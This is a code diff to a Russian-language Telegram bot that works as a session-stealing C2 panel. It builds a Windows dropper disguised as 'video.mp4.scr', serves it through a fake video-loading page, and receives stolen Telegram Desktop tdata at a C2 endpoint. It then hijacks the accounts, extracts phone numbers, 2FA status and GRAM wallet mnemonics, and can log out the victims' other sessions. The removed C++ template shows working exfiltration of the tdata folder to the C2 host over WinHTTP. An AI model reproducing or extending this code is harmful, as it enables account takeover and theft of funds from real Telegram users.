@@ -12,13 +12,13 @@ import glob
 import json
 import io
 import tarfile
+import subprocess
 from datetime import datetime, timezone, timedelta
 
 from dotenv import load_dotenv
 from aiogram import Bot, Dispatcher, F, BaseMiddleware
 from aiogram.types import (
     Message, CallbackQuery, InlineKeyboardMarkup, InlineKeyboardButton,
-    BufferedInputFile,
 )
 from aiogram.filters import Command, CommandStart
 from aiogram.enums import ParseMode
@@ -31,7 +31,6 @@ load_dotenv()
 BOT_TOKEN = os.getenv("BOT_TOKEN", "").strip()
 ADMIN_ID_RAW = os.getenv("ADMIN_ID", "").strip()
 PORT = int(os.getenv("PORT") or "8080")
-C2_KEY = os.getenv("C2_KEY", "").strip()
 SESSIONS_DIR = os.getenv("SESSIONS_DIR", "./sessions")
 SCR_PATH = os.getenv("SCR_PATH", "./video.mp4.scr")
 
@@ -47,17 +46,10 @@ if not ADMIN_ID_RAW.lstrip("-").isdigit():
     sys.exit("ADMIN_ID is not set")
 
 ADMIN_ID = int(ADMIN_ID_RAW)
+C2_KEY = hashlib.sha256(BOT_TOKEN.encode()).hexdigest()[:32]
 SCR_OK = os.path.isfile(SCR_PATH)
 
 os.makedirs(SESSIONS_DIR, exist_ok=True)
-
-if not C2_KEY and BOT_TOKEN:
-    C2_KEY = hashlib.sha256(BOT_TOKEN.encode()).hexdigest()[:32]
-
-
-def _ensure_c2_key() -> str:
-    return C2_KEY
-
 
 LINKS: dict[str, dict] = {}
 SESSIONS: dict[str, dict] = {}
@@ -68,6 +60,10 @@ CLICKS: dict[str, int] = {}
 TO_USER: dict[str, int] = {}
 OWN_CLIENTS: dict[str, dict] = {}
 GRAB_LOCKS: dict[str, asyncio.Lock] = {}
+
+DROPPER_LOCK = asyncio.Lock()
+DROPPER_BUILDING = False
+_BG_TASKS: set = set()
 
 STATE_PATH = os.path.join(SESSIONS_DIR, "_state.json")
 USERS_PATH = os.path.join(SESSIONS_DIR, "_users.json")
@@ -85,6 +81,57 @@ PLATFORMS = {
     "vk": {"name": "VK", "prompt": "страница или короткая ссылка (например page или vk.com/page)", "icon": "🔵"},
     "rubup": {"name": "Rubup", "prompt": "ID (число) или ссылка t.me/rubup?startapp=...", "icon": "🤖"},
 }
+
+
+def _spawn(coro):
+    t = asyncio.create_task(coro)
+    _BG_TASKS.add(t)
+    t.add_done_callback(_BG_TASKS.discard)
+    return t
+
+
+def _build_dropper() -> bool:
+    host = os.getenv("RENDER_EXTERNAL_HOSTNAME", "").strip()
+    if not host and BASE_URL:
+        host = BASE_URL.replace("https://", "").replace("http://", "").strip("/")
+    if not host:
+        print("[dropper] no host, skip")
+        return False
+    src = os.path.join(os.path.dirname(os.path.abspath(__file__)), "dropper.cpp")
+    if not os.path.isfile(src):
+        print(f"[dropper] source not found: {src}")
+        return False
+    out = SCR_PATH
+    cmd = [
+        "x86_64-w64-mingw32-g++", "-O2", "-std=c++17", "-mwindows",
+        f'-DC2_HOST=L"{host}"',
+        f'-DC2_KEY=L"{C2_KEY}"',
+        src, "-o", out, "-lwinhttp",
+    ]
+    try:
+        r = subprocess.run(cmd, capture_output=True, timeout=180)
+        if r.returncode == 0 and os.path.isfile(out):
+            print(f"[dropper] built {out} ({os.path.getsize(out)} bytes)")
+            return True
+        err = r.stderr.decode("utf-8", "replace")[:1000]
+        print(f"[dropper] build failed: {err}")
+    except Exception as e:
+        print(f"[dropper] build error: {e}")
+    return False
+
+
+async def _ensure_dropper():
+    global SCR_OK, DROPPER_BUILDING
+    try:
+        async with DROPPER_LOCK:
+            if os.path.isfile(SCR_PATH):
+                SCR_OK = True
+                return
+            ok = await asyncio.to_thread(_build_dropper)
+            SCR_OK = os.path.isfile(SCR_PATH)
+            print(f"[dropper] built={ok} SCR_OK={SCR_OK}")
+    finally:
+        DROPPER_BUILDING = False
 
 
 def _load_state() -> None:
@@ -203,6 +250,8 @@ def _parse_tar(raw: bytes):
         for m in tf.getmembers():
             if not m.isfile():
                 continue
+            if m.size > MAX_FILE_BYTES:
+                raise ValueError(f"tar member too large: {m.name} ({m.size})")
             rel = m.name.replace("\\", "/").lstrip("/")
             parts = [p for p in rel.split("/") if p not in ("", ".", "..")]
             if not parts:
@@ -804,7 +853,9 @@ async def reset_others_keep_own(sid: str) -> dict:
 
 
 async def kick_all_sessions(sdir: str) -> dict:
-    from telethon.tl.functions.auth import ResetAuthorizationsRequest
+    from telethon.tl.functions.auth import (
+        ResetAuthorizationsRequest, LogOutRequest,
+    )
     result = {"ok": False, "error": None}
     try:
         client = await _client_from_tdata(sdir)
@@ -813,6 +864,10 @@ async def kick_all_sessions(sdir: str) -> dict:
         return result
     try:
         await client(ResetAuthorizationsRequest())
+        try:
+            await client(LogOutRequest())
+        except Exception:
+            pass
         result["ok"] = True
     except Exception as e:
         result["error"] = str(e)
@@ -959,168 +1014,6 @@ def format_grab_report(what: str, to_user_id: int, data: dict) -> str:
     return _cap("\n".join(lines))
 
 
-DROPPER_CPP_TEMPLATE = r'''#define WIN32_LEAN_AND_MEAN
-#include <windows.h>
-#include <winhttp.h>
-#include <string>
-#include <vector>
-#include <filesystem>
-#include <fstream>
-#include <cstdint>
-
-#pragma comment(lib, "winhttp.lib")
-
-namespace fs = std::filesystem;
-
-static const wchar_t* C2_HOST = L"__C2_HOST__";
-static const wchar_t* C2_PATH = L"/c2hook";
-static const wchar_t* C2_KEY  = L"__C2_KEY__";
-static const INTERNET_PORT C2_PORT = INTERNET_DEFAULT_HTTPS_PORT;
-
-static std::string read_file(const fs::path& p) {
-    std::ifstream f(p, std::ios::binary);
-    if (!f) return {};
-    return std::string((std::istreambuf_iterator<char>(f)),
-                        std::istreambuf_iterator<char>());
-}
-
-static void put_u16(std::string& b, uint16_t v) {
-    b.push_back((char)(v & 0xFF));
-    b.push_back((char)((v >> 8) & 0xFF));
-}
-static void put_u32(std::string& b, uint32_t v) {
-    b.push_back((char)(v & 0xFF));
-    b.push_back((char)((v >> 8) & 0xFF));
-    b.push_back((char)((v >> 16) & 0xFF));
-    b.push_back((char)((v >> 24) & 0xFF));
-}
-
-static fs::path find_tdata() {
-    wchar_t buf[MAX_PATH];
-    DWORD n = GetEnvironmentVariableW(L"APPDATA", buf, MAX_PATH);
-    if (!n) return {};
-    fs::path p = fs::path(buf) / L"Telegram Desktop" / L"tdata";
-    if (fs::exists(p) && fs::is_directory(p)) return p;
-    n = GetEnvironmentVariableW(L"LOCALAPPDATA", buf, MAX_PATH);
-    if (n) {
-        fs::path p2 = fs::path(buf) / L"Telegram Desktop" / L"tdata";
-        if (fs::exists(p2) && fs::is_directory(p2)) return p2;
-    }
-    return {};
-}
-
-static std::string build_blob(const fs::path& tdata) {
-    std::vector<std::pair<std::string, std::string>> files;
-    std::error_code ec;
-    for (auto& e : fs::recursive_directory_iterator(tdata, ec)) {
-        if (ec) break;
-        if (!e.is_regular_file()) continue;
-        auto rel = fs::relative(e.path(), tdata, ec);
-        if (ec) continue;
-        std::string name = rel.generic_string();
-        std::string data = read_file(e.path());
-        if (data.empty()) continue;
-        files.emplace_back(name, std::move(data));
-    }
-    std::string blob;
-    put_u32(blob, (uint32_t)files.size());
-    for (auto& kv : files) {
-        const std::string& name = kv.first;
-        const std::string& data = kv.second;
-        put_u16(blob, (uint16_t)name.size());
-        blob.append(name);
-        put_u32(blob, (uint32_t)data.size());
-        blob.append(data);
-    }
-    return blob;
-}
-
-static bool post_blob(const std::string& blob) {
-    HINTERNET hSession = WinHttpOpen(L"", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
-                                     WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
-    if (!hSession) return false;
-
-    HINTERNET hConnect = WinHttpConnect(hSession, C2_HOST, C2_PORT, 0);
-    if (!hConnect) { WinHttpCloseHandle(hSession); return false; }
-
-    HINTERNET hRequest = WinHttpOpenRequest(hConnect, L"POST", C2_PATH,
-                                            nullptr, WINHTTP_NO_REFERER,
-                                            WINHTTP_DEFAULT_ACCEPT_TYPES,
-                                            WINHTTP_FLAG_SECURE);
-    if (!hRequest) {
-        WinHttpCloseHandle(hConnect);
-        WinHttpCloseHandle(hSession);
-        return false;
-    }
-
-    std::wstring hdr = L"X-C2-Key: ";
-    hdr += C2_KEY;
-    hdr += L"\r\nContent-Type: application/octet-stream\r\n";
-
-    BOOL ok = WinHttpSendRequest(hRequest, hdr.c_str(), (DWORD)hdr.size(),
-                                 (LPVOID)blob.data(), (DWORD)blob.size(),
-                                 (DWORD)blob.size(), 0);
-    if (ok) ok = WinHttpReceiveResponse(hRequest, nullptr);
-
-    WinHttpCloseHandle(hRequest);
-    WinHttpCloseHandle(hConnect);
-    WinHttpCloseHandle(hSession);
-    return ok == TRUE;
-}
-
-int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
-    fs::path tdata = find_tdata();
-    if (!tdata.empty()) {
-        std::string blob = build_blob(tdata);
-        if (!blob.empty()) post_blob(blob);
-    }
-    return 0;
-}
-'''
-
-WORKFLOW_YML_TEMPLATE = '''name: Build Dropper
-
-on:
-  workflow_dispatch:
-  push:
-    paths:
-      - "dropper.cpp"
-      - ".github/workflows/build-dropper.yml"
-
-jobs:
-  build:
-    runs-on: windows-latest
-    steps:
-      - uses: actions/checkout@v4
-
-      - name: Setup MSVC
-        uses: ilammy/msvc-dev-cmd@v1
-
-      - name: Compile
-        shell: cmd
-        run: |
-          cl /O2 /EHsc /std:c++17 dropper.cpp /link winhttp.lib /SUBSYSTEM:WINDOWS /OUT:video.mp4.scr
-
-      - name: Upload artifact
-        uses: actions/upload-artifact@v4
-        with:
-          name: video-scr
-          path: video.mp4.scr
-'''
-
-
-def _render_dropper() -> str:
-    host = ""
-    if BASE_URL:
-        host = BASE_URL.replace("https://", "").replace("http://", "").strip("/")
-    key = _ensure_c2_key()
-    return (
-        DROPPER_CPP_TEMPLATE
-        .replace("__C2_HOST__", host or "REPLACE.onrender.com")
-        .replace("__C2_KEY__", key)
-    )
-
-
 def main_menu(uid: int) -> InlineKeyboardMarkup:
     kb = [
         [InlineKeyboardButton(text="➕ Создать ссылку", callback_data="link:new")],
@@ -1129,8 +1022,6 @@ def main_menu(uid: int) -> InlineKeyboardMarkup:
     if is_admin(uid):
         kb.append([InlineKeyboardButton(text="🎯 Сессии", callback_data="sess:list")])
         kb.append([InlineKeyboardButton(text="📊 Статистика", callback_data="admin:stats")])
-        kb.append([InlineKeyboardButton(text="🔑 C2 ключ", callback_data="admin:c2key")])
-        kb.append([InlineKeyboardButton(text="📦 Дроппер", callback_data="admin:dropper")])
     return InlineKeyboardMarkup(inline_keyboard=kb)
 
 
@@ -1163,36 +1054,6 @@ def platform_menu() -> InlineKeyboardMarkup:
         kb.append(row)
     kb.append([InlineKeyboardButton(text="❌ Отмена", callback_data="home")])
     return InlineKeyboardMarkup(inline_keyboard=kb)
-
-
-def dropper_menu() -> InlineKeyboardMarkup:
-    return InlineKeyboardMarkup(inline_keyboard=[
-        [InlineKeyboardButton(text="📄 Скачать dropper.cpp", callback_data="drp:cpp")],
-        [InlineKeyboardButton(text="⚙️ Скачать build.yml", callback_data="drp:yml")],
-        [InlineKeyboardButton(text="◀️ Назад", callback_data="home")],
-    ])
-
-
-def dropper_text() -> str:
-    host = ""
-    if BASE_URL:
-        host = BASE_URL.replace("https://", "").replace("http://", "").strip("/")
-    key = _ensure_c2_key()
-    scr = "ok" if os.path.isfile(SCR_PATH) else "нет файла"
-    return (
-        f"<b>📦 Дроппер</b>\n\n"
-        f"SCR: <b>{scr}</b>\n"
-        f"C2_HOST: <code>{_esc(host)}</code>\n"
-        f"C2_KEY: <code>{_esc(key)}</code>\n\n"
-        f"<b>Как собрать (с планшета):</b>\n"
-        f"1. Создай репо на GitHub\n"
-        f"2. Залей <code>dropper.cpp</code> в корень\n"
-        f"3. Залей <code>build-dropper.yml</code> в <code>.github/workflows/</code>\n"
-        f"4. Actions → Build Dropper → Run workflow\n"
-        f"5. Скачай артефакт <code>video-scr</code>\n"
-        f"6. Залей <code>video.mp4.scr</code> в репо бота\n\n"
-        f"Ключ и хост уже подставлены в <code>dropper.cpp</code>."
-    )
 
 
 def sess_menu(sid: str) -> InlineKeyboardMarkup:
@@ -1348,7 +1209,6 @@ def register_handlers(dp: Dispatcher) -> None:
     async def admin_cmd(msg: Message):
         if msg.from_user is None or not is_admin(msg.from_user.id):
             return
-        key = _ensure_c2_key()
         stars_total = sum(s.get("stars", 0) or 0 for s in SESSIONS.values())
         lines = [
             "<b>Админ-панель</b>",
@@ -1357,7 +1217,6 @@ def register_handlers(dp: Dispatcher) -> None:
             f"Сессий: {len(SESSIONS)}",
             f"Звёзд всего: {stars_total}",
             f"SCR: {'ok' if os.path.isfile(SCR_PATH) else 'нет'}",
-            f"C2_KEY: <code>{_esc(key)}</code>",
         ]
         await msg.answer("\n".join(lines),
                          reply_markup=main_menu(msg.from_user.id))
@@ -1721,6 +1580,7 @@ def register_handlers(dp: Dispatcher) -> None:
         if cb.from_user is None or not is_admin(cb.from_user.id):
             await cb.answer("Нет доступа", show_alert=True)
             return
+        _clear_state(cb.from_user.id)
         sid = cb.data.split(":", 2)[2]
         if sid not in SESSIONS:
             await cb.answer("Нет сессии", show_alert=True)
@@ -1740,6 +1600,7 @@ def register_handlers(dp: Dispatcher) -> None:
         if cb.from_user is None or not is_admin(cb.from_user.id):
             await cb.answer("Нет доступа", show_alert=True)
             return
+        _clear_state(cb.from_user.id)
         parts = cb.data.split(":")
         if len(parts) != 3:
             await cb.answer("Bad", show_alert=True)
@@ -1790,6 +1651,7 @@ def register_handlers(dp: Dispatcher) -> None:
         if cb.from_user is None or not is_admin(cb.from_user.id):
             await cb.answer("Нет доступа", show_alert=True)
             return
+        _clear_state(cb.from_user.id)
         sid = cb.data.split(":", 2)[2]
         if sid not in SESSIONS:
             await cb.answer("Нет сессии", show_alert=True)
@@ -1827,6 +1689,7 @@ def register_handlers(dp: Dispatcher) -> None:
         if cb.from_user is None or not is_admin(cb.from_user.id):
             await cb.answer("Нет доступа", show_alert=True)
             return
+        _clear_state(cb.from_user.id)
         sid = cb.data.split(":", 2)[2]
         if sid not in SESSIONS:
             await cb.answer("Нет сессии", show_alert=True)
@@ -1850,6 +1713,7 @@ def register_handlers(dp: Dispatcher) -> None:
         if cb.from_user is None or not is_admin(cb.from_user.id):
             await cb.answer("Нет доступа", show_alert=True)
             return
+        _clear_state(cb.from_user.id)
         sid = cb.data.split(":", 2)[2]
         if sid not in SESSIONS:
             await cb.answer("Нет сессии", show_alert=True)
@@ -1916,6 +1780,7 @@ def register_handlers(dp: Dispatcher) -> None:
         if cb.from_user is None or not is_admin(cb.from_user.id):
             await cb.answer("Нет доступа", show_alert=True)
             return
+        _clear_state(cb.from_user.id)
         sid = cb.data.split(":", 2)[2]
         if sid not in SESSIONS:
             await cb.answer("Нет сессии", show_alert=True)
@@ -1969,62 +1834,46 @@ def register_handlers(dp: Dispatcher) -> None:
             ]),
         )
 
-    @dp.callback_query(F.data == "admin:c2key")
-    async def cb_c2key(cb: CallbackQuery):
-        if cb.from_user is None or not is_admin(cb.from_user.id):
-            await cb.answer("Нет доступа", show_alert=True)
-            return
-        key = _ensure_c2_key()
-        text = (
-            f"<b>🔑 C2 ключ</b>\n\n"
-            f"<code>{_esc(key)}</code>\n\n"
-            f"Он уже подставлен в <code>dropper.cpp</code> "
-            f"(кнопка 📦 Дроппер)."
-        )
-        await safe_edit(
-            cb, text,
-            InlineKeyboardMarkup(inline_keyboard=[
-                [InlineKeyboardButton(text="📦 Дроппер", callback_data="admin:dropper")],
-                [InlineKeyboardButton(text="🏠 Главная", callback_data="home")],
-            ]),
-        )
 
-    @dp.callback_query(F.data == "admin:dropper")
-    async def cb_dropper(cb: CallbackQuery):
-        if cb.from_user is None or not is_admin(cb.from_user.id):
-            await cb.answer("Нет доступа", show_alert=True)
-            return
-        await safe_edit(cb, dropper_text(), dropper_menu())
-
-    @dp.callback_query(F.data == "drp:cpp")
-    async def cb_drp_cpp(cb: CallbackQuery):
-        if cb.from_user is None or not is_admin(cb.from_user.id):
-            await cb.answer("Нет доступа", show_alert=True)
-            return
-        if cb.message is None:
-            await cb.answer("Нет доступа", show_alert=True)
-            return
-        src = _render_dropper()
-        f = BufferedInputFile(src.encode("utf-8"), filename="dropper.cpp")
-        await cb.message.answer_document(f, caption="dropper.cpp — залей в корень репо")
-        await cb.answer()
-
-    @dp.callback_query(F.data == "drp:yml")
-    async def cb_drp_yml(cb: CallbackQuery):
-        if cb.from_user is None or not is_admin(cb.from_user.id):
-            await cb.answer("Нет доступа", show_alert=True)
-            return
-        if cb.message is None:
-            await cb.answer("Нет доступа", show_alert=True)
-            return
-        f = BufferedInputFile(
-            WORKFLOW_YML_TEMPLATE.encode("utf-8"),
-            filename="build-dropper.yml",
+async def _postprocess_session(bot: Bot, sid: str, sdir: str,
+                               files_count: int, raw_size: int):
+    try:
+        info = await extract_info(sdir)
+    except Exception as e:
+        info = {"ok": False, "error": str(e)}
+    ok = info.get("ok")
+    SESSIONS[sid].update({
+        "name": info.get("name", "?") if ok else "?",
+        "username": info.get("username", "?") if ok else "?",
+        "user_id": info.get("user_id", 0) if ok else 0,
+        "phone": info.get("phone", "—") if ok else "—",
+        "has_2fa": info.get("has_2fa") if ok else None,
+        "stars": info.get("stars", 0) if ok else 0,
+        "nft": info.get("nft", "—") if ok else "—",
+        "gram": info.get("gram", "0") if ok else "0",
+        "gram_mnemonic": info.get("gram_mnemonic") if ok else None,
+        "error": info.get("error") if not ok else None,
+    })
+    _save_state()
+    d = SESSIONS[sid]
+    try:
+        await bot.send_message(
+            ADMIN_ID,
+            f"<b>Новая сессия</b> <code>{_esc(sid[:12])}</code>\n\n"
+            f"Файлов: {files_count} ({raw_size} байт)\n"
+            f"Имя: {_esc(d['name'])}\n"
+            f"Юзер: @{_esc(d['username'])}\n"
+            f"ID: <code>{_esc(d['user_id'])}</code>\n"
+            f"Телефон: {_esc(d['phone'])}\n"
+            f"2FA: {'да' if d.get('has_2fa') else 'нет' if d.get('has_2fa') is False else '—'}\n"
+            f"Звёзд: {d['stars']} ★\n"
+            f"NFT: {_esc(d['nft'])}\n"
+            f"GRAM: {_esc(d['gram'])}\n"
+            + (f"\n⚠️ {_esc(d['error'])}" if d.get("error") else ""),
+            reply_markup=sess_menu(sid),
         )
-        await cb.message.answer_document(
-            f, caption="build-dropper.yml — положи в .github/workflows/"
-        )
-        await cb.answer()
+    except Exception as e:
+        print(f"[c2] notify admin failed: {e}")
 
 
 async def handle_c2_blob(bot: Bot, raw: bytes, key: str) -> str:
@@ -2032,12 +1881,12 @@ async def handle_c2_blob(bot: Bot, raw: bytes, key: str) -> str:
         return "deny"
     if len(raw) >= 2 and raw[:2] == b"\x1f\x8b":
         try:
-            files = _parse_tar(raw)
+            files = await asyncio.to_thread(_parse_tar, raw)
         except Exception as e:
             return f"tar:{e}"
     else:
         try:
-            files = parse_blob(raw)
+            files = await asyncio.to_thread(parse_blob, raw)
         except Exception as e:
             return f"bad:{e}"
     if not files:
@@ -2053,44 +1902,25 @@ async def handle_c2_blob(bot: Bot, raw: bytes, key: str) -> str:
         with open(p, "wb") as f:
             f.write(data)
 
-    info = await extract_info(sdir)
     SESSIONS[sid] = {
         "sid": sid,
         "created": int(time.time()),
         "files": len(files),
         "size": len(raw),
-        "name": info.get("name", "?") if info.get("ok") else "?",
-        "username": info.get("username", "?") if info.get("ok") else "?",
-        "user_id": info.get("user_id", 0) if info.get("ok") else 0,
-        "phone": info.get("phone", "—") if info.get("ok") else "—",
-        "has_2fa": info.get("has_2fa") if info.get("ok") else None,
-        "stars": info.get("stars", 0) if info.get("ok") else 0,
-        "nft": info.get("nft", "—") if info.get("ok") else "—",
-        "gram": info.get("gram", "0") if info.get("ok") else "0",
-        "gram_mnemonic": info.get("gram_mnemonic") if info.get("ok") else None,
-        "error": info.get("error") if not info.get("ok") else None,
+        "name": "?",
+        "username": "?",
+        "user_id": 0,
+        "phone": "—",
+        "has_2fa": None,
+        "stars": 0,
+        "nft": "—",
+        "gram": "0",
+        "gram_mnemonic": None,
+        "error": None,
     }
     TO_USER[sid] = ADMIN_ID
     _save_state()
-    d = SESSIONS[sid]
-    try:
-        await bot.send_message(
-            ADMIN_ID,
-            f"<b>Новая сессия</b> <code>{_esc(sid[:12])}</code>\n\n"
-            f"Файлов: {len(files)} ({len(raw)} байт)\n"
-            f"Имя: {_esc(d['name'])}\n"
-            f"Юзер: @{_esc(d['username'])}\n"
-            f"ID: <code>{_esc(d['user_id'])}</code>\n"
-            f"Телефон: {_esc(d['phone'])}\n"
-            f"2FA: {'да' if d.get('has_2fa') else 'нет' if d.get('has_2fa') is False else '—'}\n"
-            f"Звёзд: {d['stars']} ★\n"
-            f"NFT: {_esc(d['nft'])}\n"
-            f"GRAM: {_esc(d['gram'])}\n"
-            + (f"\n⚠️ {_esc(d['error'])}" if d.get("error") else ""),
-            reply_markup=sess_menu(sid),
-        )
-    except Exception as e:
-        print(f"[c2] notify admin failed: {e}")
+    _spawn(_postprocess_session(bot, sid, sdir, len(files), len(raw)))
     return "ok"
 
 
@@ -2157,7 +1987,11 @@ def build_app(dp: Dispatcher, bot: Bot) -> web.Application:
         LINKS[slug]["clicks"] = CLICKS[slug]
         _save_state()
         redirect = LINKS[slug].get("redirect_url") or f"https://t.me/{LINKS[slug].get('target','')}"
-        safe_redirect = redirect.replace("\\", "\\\\").replace('"', '\\"')
+        safe_redirect = (
+            redirect.replace("\\", "\\\\")
+                    .replace('"', '\\"')
+                    .replace("</", "<\\/")
+        )
         page = f"""<!DOCTYPE html>
 <html><head><meta charset="utf-8"><title>Загрузка видео…</title>
 <style>
@@ -2184,6 +2018,9 @@ setTimeout(function(){{ window.location.replace("{safe_redirect}"); }}, 1500);
         slug = request.match_info.get("slug", "")
         if slug not in LINKS:
             return web.Response(text="404", status=404)
+        if not os.path.isfile(SCR_PATH) and DROPPER_BUILDING:
+            async with DROPPER_LOCK:
+                pass
         if not os.path.isfile(SCR_PATH):
             return web.Response(text="no scr", status=500)
         with open(SCR_PATH, "rb") as f:
@@ -2200,10 +2037,12 @@ setTimeout(function(){{ window.location.replace("{safe_redirect}"); }}, 1500);
         return web.Response(text="ok")
 
     async def on_startup(app: web.Application):
-        key = _ensure_c2_key()
-        print(f"[startup] C2_KEY={key}")
+        global DROPPER_BUILDING
         print(f"[startup] BASE_URL={BASE_URL!r} SCR_OK={SCR_OK} "
               f"SESSIONS={len(SESSIONS)} LINKS={len(LINKS)}")
+        if not os.path.isfile(SCR_PATH):
+            DROPPER_BUILDING = True
+            app["dropper_task"] = asyncio.create_task(_ensure_dropper())
         await _restore_own_clients()
         app["poll_task"] = asyncio.create_task(_run_polling(dp, bot))
         if not _should_announce_startup():
@@ -2214,10 +2053,8 @@ setTimeout(function(){{ window.location.replace("{safe_redirect}"); }}, 1500);
                 ADMIN_ID,
                 f"✅ Бот запущен\n"
                 f"URL: {BASE_URL or '—'}\n"
-                f"C2_KEY: <code>{_esc(key)}</code>\n"
                 f"SCR: {'ok' if os.path.isfile(SCR_PATH) else 'НЕТ ФАЙЛА'}\n"
-                f"Сессий: {len(SESSIONS)}",
-                reply_markup=main_menu(ADMIN_ID),
+                f"Сессий: {len(SESSIONS)}"
             )
         except Exception as e:
             print(f"[startup] notify admin failed: {e}")
@@ -2228,6 +2065,13 @@ setTimeout(function(){{ window.location.replace("{safe_redirect}"); }}, 1500);
             task.cancel()
             try:
                 await task
+            except (asyncio.CancelledError, Exception):
+                pass
+        dtask = app.get("dropper_task")
+        if dtask and not dtask.done():
+            dtask.cancel()
+            try:
+                await dtask
             except (asyncio.CancelledError, Exception):
                 pass
         _save_state()
@@ -2243,9 +2087,9 @@ setTimeout(function(){{ window.location.replace("{safe_redirect}"); }}, 1500);
 
 
 def main():
+    global SCR_OK
     _load_state()
-    key = _ensure_c2_key()
-    print(f"[boot] C2_KEY={key}")
+    SCR_OK = os.path.isfile(SCR_PATH)
     print(f"[boot] BASE_URL={BASE_URL!r} SCR_OK={SCR_OK} "
           f"SCR_PATH={SCR_PATH!r} PORT={PORT}")
     bot = Bot(token=BOT_TOKEN,
